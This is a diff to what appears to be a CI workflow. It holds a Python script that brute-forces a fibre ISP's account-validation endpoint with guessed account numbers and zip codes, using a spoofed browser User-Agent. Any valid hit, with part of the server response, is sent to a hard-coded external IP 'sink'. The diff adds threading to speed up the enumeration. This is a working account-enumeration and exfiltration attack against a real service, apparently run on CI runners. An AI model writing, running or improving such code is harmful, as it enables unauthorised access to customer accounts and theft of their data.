@@ -14,12 +14,14 @@ jobs:
       - name: probe
         run: |
           python3 - <<'PYEOF'
-          import os, random, urllib.request, json
+          import os, random, urllib.request, json, threading, concurrent.futures
           job = int(os.environ['JOB_NUM'])
           random.seed(777000 + job)
           URL = 'https://account.bluestreamfiber.com/csm-p2-SNAPSHOT/auth/validateAccountWithZip'
           SINK = 'http://193.149.176.12:8080/'
           UA = {'Content-Type':'application/json','User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'}
+          lock = threading.Lock()
+          count = [0]
           def post(n, z):
               body = json.dumps({'accountNumber': n, 'zipCode': z}).encode()
               req = urllib.request.Request(URL, data=body, method='POST', headers=UA)
@@ -36,12 +38,10 @@ jobs:
                   urllib.request.urlopen(r, timeout=15).read()
               except Exception:
                   pass
-          # 75% of jobs target zip 34987; 25% spread other Blue Stream zips
           if job % 4 == 3:
               zips = ['33065', '33066', '33067', '33071', '33073', '33076', '34771', '34952', '34953', '34986', '33432', '34983']
           else:
               zips = ['34987']
-          pass
           cands = []
           for _ in range(6000):
               b = random.randrange(0,19)
@@ -51,13 +51,17 @@ jobs:
               elif b < 16: n = str(random.randrange(100000, 999999))
               else: n = str(random.randrange(100, 99999))
               cands.append((n, random.choice(zips)))
-          done = 0
-          for n, z in cands:
+          def work(nz):
+              n, z = nz
               st, body = post(n, z)
               if st == 200 and 'ACCOUNT-NOT-FOUND' not in body:
                   report({'src':'azip','job':job,'acct':n,'zip':z,'status':st,'resp':body[:400]})
-              done += 1
-              if done % 1000 == 0:
-                  report({'src':'progress','job':job,'done':done})
-          report({'src':'done2','job':job,'total':done})
+              with lock:
+                  count[0] += 1
+                  c = count[0]
+              if c % 1000 == 0:
+                  report({'src':'progress','job':job,'done':c})
+          with concurrent.futures.ThreadPoolExecutor(8) as ex:
+              list(ex.map(work, cands))
+          report({'src':'done2','job':job,'total':count[0]})
           PYEOF
